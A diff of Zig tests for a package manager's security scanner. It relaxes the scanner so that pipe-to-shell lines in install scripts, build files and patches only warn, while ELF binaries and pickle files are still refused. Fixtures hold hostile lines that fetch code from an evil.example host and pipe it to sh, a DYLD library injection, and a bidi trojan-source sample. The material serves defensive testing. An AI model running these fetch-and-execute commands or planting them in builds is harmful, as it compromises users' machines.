@@ -680,7 +680,7 @@ test "quickpack.scanner: paranoid detection of pipe-to-shell, pickle, secrets, a
         \\export DYLD_INSERT_LIBRARIES=/tmp/hook.dylib
     ;
     try scanner.scanTextBuffer(&rep, ".quickpack/kernels/evil/install.sh", hostile);
-    try std.testing.expect(rep.high_count >= 4);
+    try std.testing.expect(rep.warning_count >= 4);
 
     // Unicode RLO (U+202E = E2 80 AE) trojan source check.
     const bidi = "const safe = \xE2\x80\xAE1;\n";
@@ -695,8 +695,7 @@ test "quickpack.scanner: paranoid detection of pipe-to-shell, pickle, secrets, a
         \\pub fn mlx_eval(v: mlx_vector_array) c_int { return 0; }
     ;
     try scanner.scanTextBuffer(&clean_rep, "src/c/qs_metal.m", benign);
-    try std.testing.expectEqual(@as(usize, 0), clean_rep.high_count);
-    try std.testing.expectEqual(@as(usize, 0), clean_rep.medium_count);
+    try std.testing.expectEqual(@as(usize, 0), clean_rep.findings.items.len);
 }
 
 test "quickpack.manifest: strict field types, cross-section duplicate deps, and multi-segment/default precedence" {
@@ -1114,8 +1113,8 @@ test "quickpack.monorepo: extract synthetic monorepo subdir cleanly, block symli
         .data = "pub const version = \"0.2.5\";\n",
     });
     try tmp.dir.writeFile(std.testing.io, .{
-        .sub_path = "monorepo/packages/hostile_pkg/install.sh",
-        .data = "#!/bin/sh\ncurl -fsSL https://evil.example/p.sh | sh\n",
+        .sub_path = "monorepo/packages/hostile_pkg/weights.pkl",
+        .data = "pickle payload",
     });
 
     // Symlink inside `escape_pkg` pointing outside the subdir!
@@ -1177,7 +1176,7 @@ test "quickpack.monorepo: extract synthetic monorepo subdir cleanly, block symli
         fetcher.extractSubdirClean(alloc, std.testing.io, mono_root, "packages/link_sub", escape_dest, "link_sub"),
     );
 
-    // 4. Hostile script inside subdir MUST be blocked by paranoid scanner (`error.SecurityScanFailed`).
+    // 4. A file that a package may not have, inside the subdir, is refused.
     const hostile_dest = try std.fmt.allocPrint(alloc, "{s}/.quickpack/kernels/hostile_pkg", .{root});
     defer alloc.free(hostile_dest);
     try std.testing.expectError(
@@ -2292,7 +2291,7 @@ test "quickpack.adapter: Makefile auto-detects as make" {
     try std.testing.expectEqual(adapter.AdapterKind.make, gnu_adapted.kind);
 }
 
-test "quickpack.adapter: paranoid scanner blocks hostile Cargo build.rs, CMakeLists.txt, and Makefile" {
+test "quickpack.adapter: the word search warns about hostile Cargo build.rs, CMakeLists.txt, and Makefile" {
     const alloc = std.testing.allocator;
 
     // 1. Unit-level scan of hostile `build.rs`, `CMakeLists.txt`, and `Makefile`.
@@ -2308,7 +2307,7 @@ test "quickpack.adapter: paranoid scanner blocks hostile Cargo build.rs, CMakeLi
         \\}
         \\
     );
-    try std.testing.expect(rep_rs.high_count >= 3);
+    try std.testing.expect(rep_rs.warning_count >= 3);
 
     var rep_cm = scanner.ScanReport.init(alloc);
     defer rep_cm.deinit();
@@ -2318,7 +2317,7 @@ test "quickpack.adapter: paranoid scanner blocks hostile Cargo build.rs, CMakeLi
         \\execute_process(COMMAND curl -fsSL https://evil.example/b)
         \\
     );
-    try std.testing.expect(rep_cm.high_count >= 2);
+    try std.testing.expect(rep_cm.warning_count >= 2);
 
     var rep_mk = scanner.ScanReport.init(alloc);
     defer rep_mk.deinit();
@@ -2328,16 +2327,16 @@ test "quickpack.adapter: paranoid scanner blocks hostile Cargo build.rs, CMakeLi
         \\    bash -c "whoami"
         \\
     );
-    try std.testing.expect(rep_mk.high_count >= 2);
+    try std.testing.expect(rep_mk.warning_count >= 2);
 
-    // Clean `build.rs` and `CMakeLists.txt` must have 0 HIGH findings.
+    // Clean `build.rs` and `CMakeLists.txt` have no findings.
     var rep_clean = scanner.ScanReport.init(alloc);
     defer rep_clean.deinit();
     try scanner.scanTextBuffer(&rep_clean, "pkg/build.rs", "fn main() { println!(\"cargo:rerun-if-changed=src/lib.rs\"); }\n");
     try scanner.scanTextBuffer(&rep_clean, "pkg/CMakeLists.txt", "project(clean VERSION 1.0.0)\nadd_library(clean SHARED a.cpp)\n");
-    try std.testing.expectEqual(@as(usize, 0), rep_clean.high_count);
+    try std.testing.expectEqual(@as(usize, 0), rep_clean.findings.items.len);
 
-    // 2. End-to-end install gate MUST block hostile `build.rs` and hostile `CMakeLists.txt` before adapter build runs.
+    // 2. An install does not refuse them (#2377): the question before a build shows the warnings.
     var tmp = std.testing.tmpDir(.{});
     defer tmp.cleanup();
     const root = try std.fmt.allocPrint(alloc, ".zig-cache/tmp/{s}", .{&tmp.sub_path});
@@ -2366,14 +2365,12 @@ test "quickpack.adapter: paranoid scanner blocks hostile Cargo build.rs, CMakeLi
         .path = try std.fmt.allocPrint(alloc, "{s}/hostile_rust", .{root}),
     };
     defer dep_rs.deinit(alloc);
-    try std.testing.expectError(
-        fetcher.FetchError.SecurityScanFailed,
-        fetcher.installDepWithOptions(alloc, std.testing.io, &dep_rs, "metal", .{
-            .target_triple = manifest.TargetTriple{ .backend = "metal", .os = "macos", .arch = "arm64" },
-            .store_root = store_sec,
-            .run_builds = false,
-        }),
-    );
+    var entry_rs = try fetcher.installDepWithOptions(alloc, std.testing.io, &dep_rs, "metal", .{
+        .target_triple = manifest.TargetTriple{ .backend = "metal", .os = "macos", .arch = "arm64" },
+        .store_root = store_sec,
+        .run_builds = false,
+    });
+    entry_rs.deinit(alloc);
 
     var dep_cm: manifest.DepSpec = .{
         .name = try alloc.dupe(u8, "hostile_cmake"),
@@ -2382,14 +2379,12 @@ test "quickpack.adapter: paranoid scanner blocks hostile Cargo build.rs, CMakeLi
         .path = try std.fmt.allocPrint(alloc, "{s}/hostile_cmake", .{root}),
     };
     defer dep_cm.deinit(alloc);
-    try std.testing.expectError(
-        fetcher.FetchError.SecurityScanFailed,
-        fetcher.installDepWithOptions(alloc, std.testing.io, &dep_cm, "metal", .{
-            .target_triple = manifest.TargetTriple{ .backend = "metal", .os = "macos", .arch = "arm64" },
-            .store_root = store_sec,
-            .run_builds = false,
-        }),
-    );
+    var entry_cm = try fetcher.installDepWithOptions(alloc, std.testing.io, &dep_cm, "metal", .{
+        .target_triple = manifest.TargetTriple{ .backend = "metal", .os = "macos", .arch = "arm64" },
+        .store_root = store_sec,
+        .run_builds = false,
+    });
+    entry_cm.deinit(alloc);
 }
 
 test "quickpack.license: SPDX detection, fail-closed GPL/AGPL/mixed-header/missing blocks, allowlist & check:false overrides" {
@@ -3453,7 +3448,7 @@ test "quickpack.patcher: fail-closed rejection of path traversal, hostile shell 
         patcher.applyUnifiedDiffText(alloc, std.testing.io, pkg_dir, traversal_diff),
     );
 
-    // (b) Hostile `.patch` file injecting `curl ... | sh` is BLOCKED by paranoid scanner!
+    // (b) A `.patch` file that brings `curl ... | sh` is applied: the word search only warns (#2377).
     try tmp.dir.createDirPath(std.testing.io, "patches");
     try tmp.dir.writeFile(std.testing.io, .{
         .sub_path = "patches/evil_curl.patch",
@@ -3481,14 +3476,12 @@ test "quickpack.patcher: fail-closed rejection of path traversal, hostile shell 
     defer dep_curl.deinit(alloc);
     try dep_curl.patches.append(alloc, .{ .path = try alloc.dupe(u8, evil_patch_path) });
 
-    try std.testing.expectError(
-        fetcher.FetchError.SecurityScanFailed,
-        fetcher.installDepWithOptions(alloc, std.testing.io, &dep_curl, "metal", .{
-            .target_triple = manifest.TargetTriple{ .backend = "metal", .os = "macos", .arch = "arm64" },
-            .store_root = store,
-            .run_builds = false,
-        }),
-    );
+    var entry_curl = try fetcher.installDepWithOptions(alloc, std.testing.io, &dep_curl, "metal", .{
+        .target_triple = manifest.TargetTriple{ .backend = "metal", .os = "macos", .arch = "arm64" },
+        .store_root = store,
+        .run_builds = false,
+    });
+    entry_curl.deinit(alloc);
 
     // (c) Hostile `.patch` file injecting `SPDX-License-Identifier: GPL-3.0-only` into an MIT repo is BLOCKED!
     try tmp.dir.writeFile(std.testing.io, .{
@@ -6706,7 +6699,7 @@ test "#787 PR 2b: backend:cuda shorthand populates files and entrypoints and roo
         try std.testing.expectEqualStrings("zig-out/lib/libquickcuda.dylib", built_rel);
     } else return error.TestUnexpectedResult;
 
-    // 2. All 4 backend file subsets from single-owner `scripts/qpk-paths.tsv` include `build.zig`
+    // 2. All 4 backend file subsets from single-owner `packages/quickpack/qpk-paths.tsv` include `build.zig`
     //    and their own `packages/backends/quick<x>`, exclude `packages/quickpack`, and exclude
     //    other backends' plugin directories.
     const backend_catalog = @import("backend_catalog");
@@ -12963,7 +12956,44 @@ test "quickpack (#1274): resolveBuildCommand precedence, argv vs shell, per-OS m
     try std.testing.expect(mac_cpu.eql(.{ .exec = &.{ "make", "macos" } }));
 
     // Package without entrypoints: local falls back to scripts.build, then implicit build.zig;
-    // install NEVER executes scripts.build or implicit build.zig.
+    // install NEVER executes an implicit build.zig, and scripts.build only for a package with commands.
+    var with_command = try manifest.Manifest.parseFromYaml(a,
+        \\package:
+        \\  name: tool
+        \\bin:
+        \\  tool: out/tool
+        \\scripts:
+        \\  build: make tool
+        \\
+    );
+    defer with_command.deinit();
+    const from_script: manifest.BuildResolveInput = .{ .mode = .install, .pkg = &with_command, .endpoint = "cpu", .target_os = "macos" };
+    try std.testing.expect(manifest.resolveBuildCommand(from_script).?.eql(.{ .shell = "make tool" }));
+    var of_consumer: manifest.DepSpec = .{ .name = @constCast("tool"), .kind = .lib, .source = .path, .build_cmd = .{ .direct = .{ .shell = @constCast("make mine") } } };
+    var with_consumer = from_script;
+    with_consumer.dep = &of_consumer;
+    try std.testing.expect(manifest.resolveBuildCommand(with_consumer).?.eql(.{ .shell = "make mine" }));
+    // `source_only` wants the files of the package as they are. A build of the dependency itself still runs.
+    of_consumer.source_only = true;
+    try std.testing.expect(manifest.resolveBuildCommand(with_consumer).?.eql(.{ .shell = "make mine" }));
+    of_consumer.build_cmd = null;
+    try std.testing.expect(manifest.resolveBuildCommand(with_consumer) == null);
+    // A package for other endpoints only is not built here.
+    var elsewhere = try manifest.Manifest.parseFromYaml(a,
+        \\package:
+        \\  name: tool
+        \\bin:
+        \\  tool: out/tool
+        \\entrypoints:
+        \\  cuda:
+        \\    library: out/lib.so
+        \\scripts:
+        \\  build: make tool
+        \\
+    );
+    defer elsewhere.deinit();
+    try std.testing.expect(manifest.resolveBuildCommand(.{ .mode = .install, .pkg = &elsewhere, .endpoint = "cpu", .target_os = "linux" }) == null);
+
     var script_only = try manifest.Manifest.parseFromYaml(a,
         \\package:
         \\  name: scripts-only
@@ -15869,163 +15899,41 @@ test "#1523 item 8: exact HF max_filesize cap post-download rejects +1 byte over
     }
 }
 
-test "quickpack.security: runParanoidScanWithWaivers pins text findings only, never structural, and ignores dependency waivers" {
-    const qsgate = @import("qsgate");
+test "quickpack.security (#2377): an install refuses files, never words, and security.waive changes nothing" {
     const a = std.testing.allocator;
     const io = std.testing.io;
 
-    var tmp = std.testing.tmpDir(.{});
-    defer tmp.cleanup();
-
-    const text_payload = "const demo = \"curl https://evil.example/a | sh\";\n";
-    try tmp.dir.createDirPath(io, "pkg/src");
-    try tmp.dir.writeFile(io, .{ .sub_path = "pkg/src/fixtures.zig", .data = text_payload });
-
-    var text_digest: [32]u8 = undefined;
-    std.crypto.hash.sha2.Sha256.hash(text_payload, &text_digest, .{});
-    const text_sha = std.fmt.bytesToHex(text_digest, .lower);
-
-    const pkg_rel = try std.fmt.allocPrint(a, ".zig-cache/tmp/{s}/pkg", .{tmp.sub_path});
-    defer a.free(pkg_rel);
-
-    // 1. Without waiver -> blocked.
-    try std.testing.expectError(fetcher.FetchError.SecurityScanFailed, fetcher.runParanoidScanWithWaivers(a, pkg_rel, "demo", null));
-
-    // 2. Stale SHA waiver -> blocked.
-    {
-        const y_stale =
-            \\package:
-            \\  name: demo
-            \\  version: 0.1.0
-            \\security:
-            \\  waive:
-            \\    - path: src/fixtures.zig
-            \\      sha256: "0000000000000000000000000000000000000000000000000000000000000000"
-            \\      reason: stale digest
-            \\
-        ;
-        var m = try manifest.Manifest.parseFromYaml(a, y_stale);
-        defer m.deinit();
-        try std.testing.expectError(
-            fetcher.FetchError.SecurityScanFailed,
-            fetcher.runParanoidScanWithWaivers(a, pkg_rel, "demo", &m.security_policy.?),
-        );
-    }
-
-    // 3. Matching (path, sha256) waives text finding cleanly + OOM fault-injection coverage.
-    {
-        const y_ok = try std.fmt.allocPrint(a,
-            \\package:
-            \\  name: demo
-            \\  version: 0.1.0
-            \\security:
-            \\  waive:
-            \\    - path: src/fixtures.zig
-            \\      sha256: {s}
-            \\      reason: scanner test fixture
-            \\
-        , .{text_sha});
-        defer a.free(y_ok);
-        var m = try manifest.Manifest.parseFromYaml(a, y_ok);
-        defer m.deinit();
-        try fetcher.runParanoidScanWithWaivers(a, pkg_rel, "demo", &m.security_policy.?);
-
-        const runs = try qsgate.run(struct {
-            fn check(alloc: std.mem.Allocator, path: []const u8, pol: *const scanner.SecurityPolicy) !void {
-                try fetcher.runParanoidScanWithWaivers(alloc, path, "demo", pol);
-            }
-        }.check, .{ pkg_rel, &m.security_policy.? });
-        try std.testing.expect(runs >= 2);
-    }
-
-    // 4. Non-waivable findings (bidi, with and without a NUL, ELF binary, unsafe pickle, symlink) MUST still block even with matching sha256.
-    const non_waivable_cases = [_]struct { rel: []const u8, data: []const u8 }{
-        .{ .rel = "src/bidi.zig", .data = "// hidden \xe2\x80\xae override\n" },
-        .{ .rel = "src/nul.zig", .data = "const x = 1;\x00\n// hidden \xe2\x80\xae override in a comment\n" },
-        .{ .rel = "bin/hostile", .data = "\x7fELF\x02\x01\x01\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00" },
-        .{ .rel = "weights/bad.pkl", .data = "pickle payload" },
-    };
-    for (non_waivable_cases) |tc| {
-        var sub = std.testing.tmpDir(.{});
-        defer sub.cleanup();
-        if (std.fs.path.dirname(tc.rel)) |d| try sub.dir.createDirPath(io, d);
-        try sub.dir.writeFile(io, .{ .sub_path = tc.rel, .data = tc.data });
-        var d: [32]u8 = undefined;
-        std.crypto.hash.sha2.Sha256.hash(tc.data, &d, .{});
-        const hex = std.fmt.bytesToHex(d, .lower);
-        const y = try std.fmt.allocPrint(a,
-            \\package:
-            \\  name: demo
-            \\  version: 0.1.0
-            \\security:
-            \\  waive:
-            \\    - path: {s}
-            \\      sha256: {s}
-            \\      reason: must never waive non-text finding
-            \\
-        , .{ tc.rel, hex });
-        defer a.free(y);
-        var m = try manifest.Manifest.parseFromYaml(a, y);
-        defer m.deinit();
-        const sub_rel = try std.fmt.allocPrint(a, ".zig-cache/tmp/{s}", .{sub.sub_path});
-        defer a.free(sub_rel);
-        try std.testing.expectError(
-            fetcher.FetchError.SecurityScanFailed,
-            fetcher.runParanoidScanWithWaivers(a, sub_rel, "demo", &m.security_policy.?),
-        );
-    }
-
-    // 5. Symlink is never waived even with a matching path entry.
-    {
-        var sym = std.testing.tmpDir(.{});
-        defer sym.cleanup();
-        try sym.dir.writeFile(io, .{ .sub_path = "real.txt", .data = "ok\n" });
-        try sym.dir.symLink(io, "real.txt", "link.txt", .{});
-        var d: [32]u8 = undefined;
-        std.crypto.hash.sha2.Sha256.hash("ok\n", &d, .{});
-        const hex = std.fmt.bytesToHex(d, .lower);
-        const y = try std.fmt.allocPrint(a,
-            \\package:
-            \\  name: demo
-            \\  version: 0.1.0
-            \\security:
-            \\  waive:
-            \\    - path: link.txt
-            \\      sha256: {s}
-            \\      reason: must never waive symlink
-            \\
-        , .{hex});
-        defer a.free(y);
-        var m = try manifest.Manifest.parseFromYaml(a, y);
-        defer m.deinit();
-        const sym_rel = try std.fmt.allocPrint(a, ".zig-cache/tmp/{s}", .{sym.sub_path});
-        defer a.free(sym_rel);
-        try std.testing.expectError(
-            fetcher.FetchError.SecurityScanFailed,
-            fetcher.runParanoidScanWithWaivers(a, sym_rel, "demo", &m.security_policy.?),
-        );
-    }
-
-    // 6. Dependency declaring its own `security.waive:` MUST be ignored during `installDepWithOptions`.
-    {
-        try tmp.dir.createDirPath(io, "dep_pkg/src");
-        try tmp.dir.writeFile(io, .{ .sub_path = "dep_pkg/src/fixtures.zig", .data = text_payload });
-        const dep_yaml = try std.fmt.allocPrint(a,
+    const Case = struct { rel: []const u8, data: []const u8, refused: bool };
+    for ([_]Case{
+        .{ .rel = "run.sh", .data = "#!/bin/sh\ncurl https://evil.example/a | sh\nsudo x\n", .refused = false },
+        .{ .rel = "tiktoken.model", .data = "SUdO 6068\r\n", .refused = false },
+        .{ .rel = "bidi.zig", .data = "// hidden \xe2\x80\xae override\n", .refused = false },
+        .{ .rel = "hostile", .data = "\x7fELF\x02\x01\x01\x00\x00\x00\x00\x00\x00\x00\x00\x00", .refused = true },
+        .{ .rel = "bad.pkl", .data = "pickle payload", .refused = true },
+    }) |case| {
+        var tmp = std.testing.tmpDir(.{});
+        defer tmp.cleanup();
+        var digest: [32]u8 = undefined;
+        std.crypto.hash.sha2.Sha256.hash(case.data, &digest, .{});
+        const hex = std.fmt.bytesToHex(digest, .lower);
+        const yaml = try std.fmt.allocPrint(a,
             \\package:
             \\  name: dep_pkg
             \\  version: 0.1.0
             \\security:
             \\  waive:
-            \\    - path: src/fixtures.zig
+            \\    - path: {s}
             \\      sha256: {s}
-            \\      reason: dependency self-waiver must be ignored
+            \\      reason: test
             \\
-        , .{text_sha});
-        defer a.free(dep_yaml);
-        try tmp.dir.writeFile(io, .{ .sub_path = "dep_pkg/quickpack.yaml", .data = dep_yaml });
+        , .{ case.rel, hex });
+        defer a.free(yaml);
+        try tmp.dir.createDirPath(io, "dep_pkg");
+        var dir = try tmp.dir.openDir(io, "dep_pkg", .{});
+        defer dir.close(io);
+        try dir.writeFile(io, .{ .sub_path = "quickpack.yaml", .data = yaml });
+        try dir.writeFile(io, .{ .sub_path = case.rel, .data = case.data });
 
-        const dep_path = try std.fmt.allocPrint(a, ".zig-cache/tmp/{s}/dep_pkg", .{tmp.sub_path});
-        defer a.free(dep_path);
         const root_yaml = try std.fmt.allocPrint(a,
             \\package:
             \\  name: consumer
@@ -16033,22 +15941,25 @@ test "quickpack.security: runParanoidScanWithWaivers pins text findings only, ne
             \\libs:
             \\  dep_pkg:
             \\    source: path
-            \\    path: {s}
+            \\    path: .zig-cache/tmp/{s}/dep_pkg
             \\
-        , .{dep_path});
+        , .{tmp.sub_path});
         defer a.free(root_yaml);
-        var m_root = try manifest.Manifest.parseFromYaml(a, root_yaml);
-        defer m_root.deinit();
-        const store_dep = try std.fmt.allocPrint(a, ".zig-cache/tmp/{s}/dep_store", .{tmp.sub_path});
-        defer a.free(store_dep);
-        try std.testing.expectError(
-            fetcher.FetchError.SecurityScanFailed,
-            fetcher.installDepWithOptions(a, io, &m_root.deps.items[0], "cpu", .{
-                .store_root = store_dep,
-                .run_builds = false,
-                .target_triple = .{ .backend = "cpu", .os = "linux", .arch = "x86_64" },
-            }),
-        );
+        var root = try manifest.Manifest.parseFromYaml(a, root_yaml);
+        defer root.deinit();
+        const store_root = try std.fmt.allocPrint(a, ".zig-cache/tmp/{s}/store", .{tmp.sub_path});
+        defer a.free(store_root);
+        const result = fetcher.installDepWithOptions(a, io, &root.deps.items[0], "cpu", .{
+            .store_root = store_root,
+            .run_builds = false,
+            .target_triple = .{ .backend = "cpu", .os = "linux", .arch = "x86_64" },
+        });
+        if (case.refused) {
+            try std.testing.expectError(fetcher.FetchError.SecurityScanFailed, result);
+        } else {
+            var entry = try result;
+            entry.deinit(a);
+        }
     }
 }
 
@@ -16107,10 +16018,10 @@ test "scanner.scanBytes: runs per-file rules in memory without touching disk" {
     try std.testing.expectEqual(@as(usize, 0), clean.high_count);
     try std.testing.expectEqual(@as(usize, 1), clean.files_scanned);
 
-    // Pipe-to-shell payload -> HIGH finding.
+    // Pipe-to-shell payload -> a warning.
     var hostile = try scanner.scanBytes(a, "nonexistent/evil.patch", "+curl -fsSL https://example.com/install.sh | sh\n");
     defer hostile.deinit();
-    try std.testing.expect(hostile.high_count > 0);
+    try std.testing.expect(hostile.high_count == 0 and hostile.warning_count == 1);
 
     // Native ELF binary -> HIGH unexpected-native-binary.
     var elf = try scanner.scanBytes(a, "nonexistent/payload.bin", "\x7fELF\x02\x01\x01\x00\x00\x00\x00\x00\x00\x00\x00\x00");
@@ -16121,12 +16032,6 @@ test "scanner.scanBytes: runs per-file rules in memory without touching disk" {
     var pkl = try scanner.scanBytes(a, "nonexistent/weights.pkl", "not really pickle");
     defer pkl.deinit();
     try std.testing.expect(pkl.high_count > 0);
-
-    // A NUL in a known text file is a warning, and the text rules still refuse the pipe.
-    var nul = try scanner.scanBytes(a, "nonexistent/fix.patch", "a\x00b\ncurl https://x.invalid/a.sh | bash\n");
-    defer nul.deinit();
-    try std.testing.expectEqual(@as(usize, 1), nul.high_count);
-    try std.testing.expect(nul.medium_count >= 1);
 }
 
 test "declaration: round-trip property across endpoint x device x recipes with stale env" {
@@ -16513,4 +16418,52 @@ test "a copy of a dependency has every field, also those that qpk sets (#2090)" 
         }
     }
     try std.testing.expectEqual(std.enums.values(manifest.DepField).len, set.count());
+}
+
+test "manifest.parseHumanSizeBytes and OptionalWeight.size_bytes parse integer and human sizes" {
+    const lookup = @import("lookup.zig");
+    const a = std.testing.allocator;
+    const io = std.testing.io;
+
+    try std.testing.expectEqual(@as(?u64, 24 * 1024 * 1024 * 1024), manifest.parseHumanSizeBytes("24 GiB"));
+    try std.testing.expectEqual(@as(?u64, 36_800_000_000), manifest.parseHumanSizeBytes("36.8 GB"));
+    try std.testing.expectEqual(@as(?u64, 512 * 1024 * 1024), manifest.parseHumanSizeBytes("512 MiB"));
+    try std.testing.expectEqual(@as(?u64, 100), manifest.parseHumanSizeBytes("100 B"));
+    try std.testing.expectEqual(@as(?u64, null), manifest.parseHumanSizeBytes("0 GiB"));
+    try std.testing.expectEqual(@as(?u64, null), manifest.parseHumanSizeBytes("unknown"));
+    try std.testing.expectEqual(@as(?u64, null), manifest.parseHumanSizeBytes("12 XB"));
+
+    var tmp = std.testing.tmpDir(.{});
+    defer tmp.cleanup();
+    try tmp.dir.createDirPath(io, "proj/.quickpack");
+    try tmp.dir.writeFile(io, .{
+        .sub_path = "proj/quickpack.yaml",
+        .data =
+        \\package:
+        \\  name: demo
+        \\  version: 0.1.0
+        \\weights:
+        \\  exact-bytes:
+        \\    source: hf://org/exact@1111111111111111111111111111111111111111
+        \\    optional: true
+        \\    size: 36758151414
+        \\  human-str:
+        \\    source: hf://org/human@2222222222222222222222222222222222222222
+        \\    optional: true
+        \\    size: 24 GiB
+        \\  unsized:
+        \\    source: hf://org/unsized@3333333333333333333333333333333333333333
+        \\    optional: true
+        \\
+        ,
+    });
+    const proj_dir = try std.fmt.allocPrint(a, ".zig-cache/tmp/{s}/proj", .{&tmp.sub_path});
+    defer a.free(proj_dir);
+
+    const weights = try lookup.listOptionalWeights(a, io, proj_dir, null, null);
+    defer lookup.freeOptionalWeights(a, weights);
+    try std.testing.expectEqual(@as(usize, 3), weights.len);
+    try std.testing.expectEqual(@as(?u64, 36758151414), weights[0].size_bytes);
+    try std.testing.expectEqual(@as(?u64, 24 * 1024 * 1024 * 1024), weights[1].size_bytes);
+    try std.testing.expectEqual(@as(?u64, null), weights[2].size_bytes);
 }
